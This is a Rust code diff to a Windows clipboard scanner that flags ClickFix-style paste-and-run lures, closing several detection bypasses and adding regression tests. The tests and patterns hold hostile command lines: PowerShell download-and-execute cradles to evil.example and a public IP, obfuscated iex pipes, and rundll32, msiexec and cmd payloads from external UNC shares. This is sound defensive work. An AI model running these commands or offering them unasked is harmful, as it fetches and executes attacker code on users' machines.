@@ -25,13 +25,8 @@ use windows_sys::Win32::System::Memory::{GlobalLock, GlobalSize, GlobalUnlock};
 /// Win32 `CF_UNICODETEXT` clipboard format ID (13).
 const CF_UNICODETEXT: u32 = 13;
 /// Hard ceiling on clipboard bytes inspected in RAM (64 KiB — blocks leading-space
-/// and multi-line filler padding bypasses while staying tiny in RAM, `v1.10.2` N-05b).
+/// and multi-line filler padding bypasses while staying tiny in RAM, `v1.11.0`).
 const MAX_CLIPBOARD_INSPECT_BYTES: usize = 64 * 1024;
-/// Maximum non-empty leading lines evaluated per clipboard snapshot.
-const MAX_HEAD_LINES_INSPECTED: usize = 32;
-/// Maximum non-empty trailing lines also evaluated when a clipboard exceeds `MAX_HEAD_LINES_INSPECTED`
-/// so prepending 33+ filler lines before a ClickFix cradle cannot bypass detection (N-05b).
-const MAX_TAIL_LINES_INSPECTED: usize = 16;
 
 /// Well-known official developer installer domains whose `irm ... | iex` one-liners
 /// should be surfaced as a gentle `suspicious` confirmation rather than a red
@@ -204,14 +199,10 @@ pub fn assess_clipboard_text(text: &str, sequence_number: u32) -> Option<RawClip
         return None;
     }
 
-    // Evaluate head lines AND tail lines when the payload has many filler lines (N-05b).
+    // Evaluate EVERY non-empty line within the bounded 64 KiB window (zero middle blind spot, R-03).
     let mut best_suspicious: Option<RawClipboardThreat> = None;
     let total_lines = non_empty_lines.len();
-    let tail_start = total_lines.saturating_sub(MAX_TAIL_LINES_INSPECTED);
-    for (idx, line) in non_empty_lines.iter().enumerate() {
-        if idx >= MAX_HEAD_LINES_INSPECTED && idx < tail_start {
-            continue;
-        }
+    for line in &non_empty_lines {
         if let Some(hit) = assess_single_command_line(line, sequence_number) {
             if hit.risk_level == "malicious" {
                 return Some(hit);
@@ -370,41 +361,185 @@ fn extract_url_hosts(norm: &str) -> Vec<String> {
     hosts
 }
 
-/// Strictly verifies that a PowerShell remote-install one-liner references ONLY
-/// recognized official developer installer domains (N-05a fix — blocks `?src=get.scoop.sh`
-/// query spoofing, `# astral.sh` comment spoofing, and `user@host` authority spoofing).
+/// Strictly verifies that a PowerShell remote-install one-liner is a SINGLE
+/// unchained command referencing ONLY recognized official developer installer
+/// domains (`v1.11.0`, N-05a / R-02 / R-08).
+///
+/// Rejects `;`, `&`, newlines, multi-download chains, `?src=` query spoofing,
+/// `# comment` spoofing, and `user@host` authority spoofing; allows benign
+/// PowerShell download flags such as `-UseBasicParsing` / `-useb` / `-Uri`.
 fn has_official_dev_installer_host(norm: &str) -> bool {
     let code_only = norm.split('#').next().unwrap_or(norm);
-    let url_hosts = extract_url_hosts(code_only);
-    if !url_hosts.is_empty() {
-        return url_hosts.iter().all(|h| host_matches_official_allowlist(h));
+    // Any command chaining (`;`, `&`, newline) disqualifies allowlist downgrade (R-02).
+    if code_only.contains(';')
+        || code_only.contains('&')
+        || code_only.contains('\n')
+        || code_only.contains('\r')
+    {
+        return false;
     }
 
-    // Support schemeless official one-liners such as `irm get.scoop.sh | iex`.
+    let url_hosts = extract_url_hosts(code_only);
+    if !url_hosts.is_empty() && !url_hosts.iter().all(|h| host_matches_official_allowlist(h)) {
+        return false;
+    }
+
+    // Check EVERY `irm` / `iwr` invocation in the line so a second schemeless host cannot hide (R-02).
     let tokens: Vec<&str> = code_only.split_whitespace().collect();
+    let mut dl_cmd_count = 0usize;
+    let mut matched_target = false;
     for (idx, tok) in tokens.iter().enumerate() {
         let cmd = tok.trim_matches(|c| c == '"' || c == '\'' || c == '(');
         if matches!(
             cmd,
             "irm" | "invoke-restmethod" | "iwr" | "invoke-webrequest"
         ) {
-            // Skip optional `-Uri` flag if present.
+            dl_cmd_count += 1;
+            if dl_cmd_count > 1 {
+                return false;
+            }
+            // Skip benign flags such as `-Uri`, `-u`, `-useb`, `-UseBasicParsing` (R-08).
             let mut target_idx = idx + 1;
-            if let Some(next) = tokens.get(target_idx) {
+            while let Some(next) = tokens.get(target_idx) {
                 let n = next.trim_matches(|c| c == '"' || c == '\'');
-                if n == "-uri" || n == "-u" {
+                if matches!(n, "-uri" | "-u" | "-useb" | "-usebasicparsing") {
                     target_idx += 1;
+                } else {
+                    break;
                 }
             }
-            if let Some(target) = tokens.get(target_idx) {
-                let clean = target.trim_matches(|c| matches!(c, '"' | '\'' | '(' | ')' | ';'));
-                let host = clean.split('/').next().unwrap_or("");
-                let host = host.rsplit('@').next().unwrap_or("");
-                return host_matches_official_allowlist(host);
+            let Some(target) = tokens.get(target_idx) else {
+                return false;
+            };
+            let clean = target.trim_matches(|c| matches!(c, '"' | '\'' | '(' | ')' | ';'));
+            let without_scheme = clean
+                .strip_prefix("https://")
+                .or_else(|| clean.strip_prefix("http://"))
+                .unwrap_or(clean);
+            let host = without_scheme
+                .split(['/', '?', '#'])
+                .next()
+                .unwrap_or("")
+                .rsplit('@')
+                .next()
+                .unwrap_or("");
+            if !host_matches_official_allowlist(host) {
+                return false;
+            }
+            matched_target = true;
+        }
+    }
+
+    matched_target || (!url_hosts.is_empty() && dl_cmd_count == 0)
+}
+
+/// Extracts all UNC server hostnames from `\\<host>\...` tokens in `deobf` (`v1.11.0`, R-04).
+fn extract_unc_hosts(deobf: &str) -> Vec<String> {
+    let mut hosts = Vec::new();
+    let mut rest = deobf;
+    while let Some(pos) = rest.find(r"\\") {
+        let after = &rest[pos + 2..];
+        let end = after
+            .find(|c: char| {
+                c.is_whitespace() || matches!(c, '\\' | '/' | '"' | '\'' | ';' | '&' | '|' | ')')
+            })
+            .unwrap_or(after.len());
+        let host = &after[..end];
+        if !host.is_empty() && host != "." && host != "?" {
+            hosts.push(host.to_string());
+        }
+        rest = &after[end..];
+    }
+    hosts
+}
+
+/// Returns `true` when a UNC host appears to be an external/public IPv4 or public FQDN
+/// rather than a local LAN/school server hostname (`v1.11.0`, R-04).
+fn is_external_unc_host(raw_host: &str) -> bool {
+    let host = raw_host
+        .split('@')
+        .next()
+        .unwrap_or(raw_host)
+        .split(':')
+        .next()
+        .unwrap_or(raw_host)
+        .trim_end_matches('.');
+    if host.is_empty() {
+        return false;
+    }
+    if let Ok(ip) = host.parse::<std::net::Ipv4Addr>() {
+        let octets = ip.octets();
+        let is_cgnat = octets[0] == 100 && (64..=127).contains(&octets[1]);
+        return !(ip.is_private()
+            || ip.is_loopback()
+            || ip.is_link_local()
+            || ip.is_unspecified()
+            || is_cgnat);
+    }
+    if host.contains('.') {
+        let internal_suffixes = [".local", ".lan", ".home", ".internal", ".corp", ".arpa"];
+        return !internal_suffixes.iter().any(|suf| host.ends_with(suf));
+    }
+    false
+}
+
+/// Strictly checks whether a `rundll32` line is a benign network-printer setup command
+/// (`rundll32 printui.dll,PrintUIEntry ... /n \\lan-printer\share`) (`v1.11.0`, R-01 fix).
+///
+/// Requires `printui.dll,printuientry` to be the VERY FIRST argument immediately after
+/// `rundll32(.exe)`, forbids command chaining / remote URLs / WebDAV / external UNC hosts,
+/// and forbids any `\\` path outside the `/n` printer parameter.
+fn is_benign_printui_command(deobf: &str) -> bool {
+    if deobf.contains(';')
+        || deobf.contains('&')
+        || deobf.contains('|')
+        || deobf.contains("http://")
+        || deobf.contains("https://")
+        || deobf.contains("@ssl")
+        || deobf.contains("davwwwroot")
+        || deobf.contains("scrobj.dll")
+    {
+        return false;
+    }
+    let tokens: Vec<&str> = deobf.split_whitespace().collect();
+    let mut idx = 0usize;
+    if tokens
+        .get(idx)
+        .is_some_and(|t| matches!(*t, "cmd" | "cmd.exe"))
+        && tokens.get(idx + 1).is_some_and(|t| *t == "/c")
+    {
+        idx += 2;
+    }
+    if !tokens
+        .get(idx)
+        .is_some_and(|t| matches!(*t, "rundll32" | "rundll32.exe"))
+    {
+        return false;
+    }
+    let Some(first_arg) = tokens.get(idx + 1) else {
+        return false;
+    };
+    if *first_arg != "printui.dll,printuientry" {
+        return false;
+    }
+    // Every UNC path in the remaining arguments must belong to `/n` (printer share) and be internal.
+    let rest = &tokens[idx + 2..];
+    for (i, tok) in rest.iter().enumerate() {
+        if tok.contains(r"\\") {
+            let glued_n = tok.starts_with(r"/n\\") || tok.starts_with(r"-n\\");
+            let prev_is_n = i > 0 && matches!(rest[i - 1], "/n" | "-n");
+            if !glued_n && !prev_is_n {
+                return false;
+            }
+            if extract_unc_hosts(tok)
+                .iter()
+                .any(|h| is_external_unc_host(h))
+            {
+                return false;
             }
         }
     }
-    false
+    true
 }
 
 fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawClipboardThreat> {
@@ -413,6 +548,10 @@ fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawCli
     let deobf = norm.replace('"', "");
     let has_remote_url = norm.contains("http://") || norm.contains("https://");
     let has_unc_share = deobf.contains(r"\\");
+    let has_external_unc = has_unc_share
+        && extract_unc_hosts(&deobf)
+            .iter()
+            .any(|h| is_external_unc_host(h));
     let has_webdav = deobf.contains("@ssl") || deobf.contains("davwwwroot");
     let has_captcha_lure = deobf.contains("not a robot")
         || deobf.contains("human verification")
@@ -436,19 +575,19 @@ fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawCli
         ));
     }
 
-    // 2. msiexec silent remote MSI install (`msiexec /i https://...` or UNC).
+    // 2. msiexec silent remote MSI install (`msiexec /i https://...` or UNC, R-04 / N-06).
     if (deobf.contains("msiexec ") || deobf.contains("msiexec.exe"))
         && (deobf.contains(" /i ") || deobf.contains(" -i "))
         && (has_remote_url || has_unc_share)
     {
-        if !has_remote_url && !has_webdav {
-            // Plain internal UNC share (common for school/enterprise software deployment, N-06).
+        if !has_remote_url && !has_webdav && !has_external_unc {
+            // Plain internal LAN UNC share (common for school/enterprise software deployment, N-06).
             return Some(build_threat(
                 sequence_number,
                 "ClickFix.MsiexecUncInstall",
                 "suspicious",
                 "剪貼簿包含透過區網 UNC 路徑執行的 msiexec 安裝指令；若是單位內部軟體部署請確認伺服器來源可信。",
-                "Clipboard contains an msiexec install from a UNC network share. Verify the internal server is trusted before running.",
+                "Clipboard contains an msiexec install from an internal UNC share. Verify the internal server is trusted before running.",
                 line,
             ));
         }
@@ -462,37 +601,32 @@ fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawCli
         ));
     }
 
-    // 3. rundll32 / regsvr32 remote or UNC payload execution.
+    // 3. rundll32 / regsvr32 remote or UNC payload execution (strict printui check, R-01 / R-04).
     if (deobf.contains("rundll32") || deobf.contains("regsvr32"))
         && (has_remote_url || has_unc_share || deobf.contains("scrobj.dll"))
+        && !is_benign_printui_command(&deobf)
     {
-        let is_printer_ui = deobf.contains("printui.dll,printuientry")
-            && !has_remote_url
-            && !has_webdav
-            && !deobf.contains("scrobj.dll");
-        if !is_printer_ui {
-            if !has_remote_url && !has_webdav && !deobf.contains("scrobj.dll") {
-                return Some(build_threat(
-                    sequence_number,
-                    "ClickFix.LolbinUncExec",
-                    "suspicious",
-                    "剪貼簿包含透過區網 UNC 路徑呼叫 rundll32／regsvr32 的指令，執行前請確認來源可信。",
-                    "Clipboard contains a rundll32/regsvr32 command targeting a UNC share. Verify the source is trusted.",
-                    line,
-                ));
-            }
+        if !has_remote_url && !has_webdav && !has_external_unc && !deobf.contains("scrobj.dll") {
             return Some(build_threat(
                 sequence_number,
-                "ClickFix.LolbinRemoteExec",
-                "malicious",
-                "剪貼簿偵測到 rundll32／regsvr32 遠端載入指令（高風險木馬植入手法），建議立即清空剪貼簿！",
-                "Clipboard contains a remote rundll32/regsvr32 execution command (high-risk dropper technique)!",
+                "ClickFix.LolbinUncExec",
+                "suspicious",
+                "剪貼簿包含透過區網 UNC 路徑呼叫 rundll32／regsvr32 的指令，執行前請確認來源可信。",
+                "Clipboard contains a rundll32/regsvr32 command targeting an internal UNC share. Verify the source is trusted.",
                 line,
             ));
         }
+        return Some(build_threat(
+            sequence_number,
+            "ClickFix.LolbinRemoteExec",
+            "malicious",
+            "剪貼簿偵測到 rundll32／regsvr32 遠端載入指令（高風險木馬植入手法），建議立即清空剪貼簿！",
+            "Clipboard contains a remote rundll32/regsvr32 execution command (high-risk dropper technique)!",
+            line,
+        ));
     }
 
-    // 4. PowerShell / WebDAV encoded or download-and-execute cradle (N-05c, N-05d, N-05f).
+    // 4. PowerShell / WebDAV / UNC script or download-and-execute cradle (N-05 / R-02 / R-04 / R-08).
     let has_ps = deobf.contains("powershell") || deobf.contains("pwsh");
     let has_ps_encoded = has_powershell_encoded_flag(&deobf) || deobf.contains("frombase64string");
     let has_ps_iex = deobf.contains("iex") || deobf.contains("invoke-expression");
@@ -519,13 +653,20 @@ fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawCli
             || deobf.contains("; &")
             || deobf.contains(";&")
             || deobf.contains("&& "));
-    let is_bare_ps_cradle = (has_ps_dl_cmd && has_ps_iex) || (has_ps_net && has_ps_file_drop_exec);
+    // Generic download-piped-to-anything catches obfuscated iex such as `| & ('ie'+'x')` or `|.(gcm i*x)` (R-08).
+    let has_ps_pipe_any = has_ps_dl_cmd && deobf.contains('|');
+    let is_bare_ps_cradle =
+        (has_ps_dl_cmd && has_ps_iex) || has_ps_pipe_any || (has_ps_net && has_ps_file_drop_exec);
     let has_webdav_shell =
         has_webdav && (has_ps || deobf.contains("cmd ") || deobf.contains("cmd.exe"));
+    let has_shell_unc_exec = has_unc_share
+        && ((has_ps && (deobf.contains(" -file ") || deobf.contains(" -f ")))
+            || ((deobf.contains("cmd ") || deobf.contains("cmd.exe")) && deobf.contains("start ")));
 
     if (has_ps && (has_ps_exec || has_ps_file_drop_exec) && (has_ps_net || has_ps_encoded))
         || is_bare_ps_cradle
         || has_webdav_shell
+        || has_shell_unc_exec
     {
         if has_webdav_shell {
             return Some(build_threat(
@@ -534,6 +675,26 @@ fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawCli
                 "malicious",
                 "剪貼簿偵測到透過 WebDAV（@SSL / DavWWWRoot）遠端執行腳本的指令，極高機率為釣魚攻擊，請立即清空剪貼簿！",
                 "Clipboard contains a WebDAV (@SSL / DavWWWRoot) remote script execution command (high-risk ClickFix lure)!",
+                line,
+            ));
+        }
+        if has_shell_unc_exec && !has_remote_url && !has_ps_encoded {
+            if has_external_unc || is_hidden_window_ps(&deobf) || has_captcha_lure {
+                return Some(build_threat(
+                    sequence_number,
+                    "ClickFix.UncRemoteShellExec",
+                    "malicious",
+                    "剪貼簿偵測到透過外部網路共享（UNC／WebDAV 回退）執行系統腳本的高風險指令，請立即清空剪貼簿！",
+                    "Clipboard contains a shell command executing a script from an external UNC share (SMB/WebDAV ClickFix lure)!",
+                    line,
+                ));
+            }
+            return Some(build_threat(
+                sequence_number,
+                "ClickFix.UncShellExec",
+                "suspicious",
+                "剪貼簿包含從區網 UNC 共享執行腳本的指令，貼上執行前請確認內部伺服器來源可信。",
+                "Clipboard contains a shell command executing a script from a UNC share. Verify the source is trusted.",
                 line,
             ));
         }
@@ -891,8 +1052,78 @@ mod tests {
             18
         )
         .is_none());
+        assert!(
+            assess_clipboard_text(r"rundll32 printui.dll,PrintUIEntry /in /n\\srv\prn", 18)
+                .is_none()
+        );
         let unc_msi = assess_clipboard_text(r"msiexec /i \\fileserver\deploy\app.msi /qn", 19)
             .expect("unc msi reminder");
         assert_eq!(unc_msi.risk_level, "suspicious");
+    }
+
+    #[test]
+    fn blocks_v1110_r01_to_r08_reaudit_bypasses() {
+        // R-01: trailing `printui.dll,PrintUIEntry` MUST NOT silence malicious rundll32!
+        let r01 = r"rundll32 \\203.0.113.7\s\x.dll,Run printui.dll,PrintUIEntry";
+        assert_eq!(
+            assess_clipboard_text(r01, 20).expect("R-01").risk_level,
+            "malicious"
+        );
+
+        // R-02: chained second host after official scoop URL MUST stay malicious!
+        for cmd in [
+            "irm https://get.scoop.sh | iex; irm evil.example/p.ps1 | iex",
+            "irm get.scoop.sh | iex; irm 203.0.113.7/p | iex",
+        ] {
+            assert_eq!(
+                assess_clipboard_text(cmd, 21)
+                    .unwrap_or_else(|| panic!("R-02 must stay malicious: {cmd}"))
+                    .risk_level,
+                "malicious"
+            );
+        }
+
+        // R-03: middle line between 32 leading & 16 trailing filler lines MUST be caught!
+        let mid_payload = format!(
+            "{}irm https://evil.example/mid.ps1 | iex\n{}",
+            "echo leading filler padding line\n".repeat(34),
+            "echo trailing filler padding line\n".repeat(18)
+        );
+        assert_eq!(
+            assess_clipboard_text(&mid_payload, 22)
+                .expect("R-03 middle line")
+                .risk_level,
+            "malicious"
+        );
+
+        // R-04: public-IP UNC msiexec, PowerShell -File UNC, and cmd start UNC!
+        for cmd in [
+            r"msiexec /i \\203.0.113.7\s\x.msi",
+            r"powershell -w h -File \\203.0.113.7\s\a.ps1",
+            r"cmd /c start \\203.0.113.7\s\a.bat",
+        ] {
+            assert_eq!(
+                assess_clipboard_text(cmd, 23)
+                    .unwrap_or_else(|| panic!("R-04 must catch: {cmd}"))
+                    .risk_level,
+                "malicious"
+            );
+        }
+
+        // R-08: obfuscated iex pipe variants + official `iwr -useb get.scoop.sh | iex`!
+        for cmd in [
+            "irm https://evil.example/p | & ('ie'+'x')",
+            "irm evil.example/p|.(gcm i*x)",
+        ] {
+            assert_eq!(
+                assess_clipboard_text(cmd, 24)
+                    .unwrap_or_else(|| panic!("R-08 must catch: {cmd}"))
+                    .risk_level,
+                "malicious"
+            );
+        }
+        let scoop_iwr = assess_clipboard_text("iwr -useb get.scoop.sh | iex", 25)
+            .expect("R-08 scoop iwr -useb");
+        assert_eq!(scoop_iwr.risk_level, "suspicious");
     }
 }
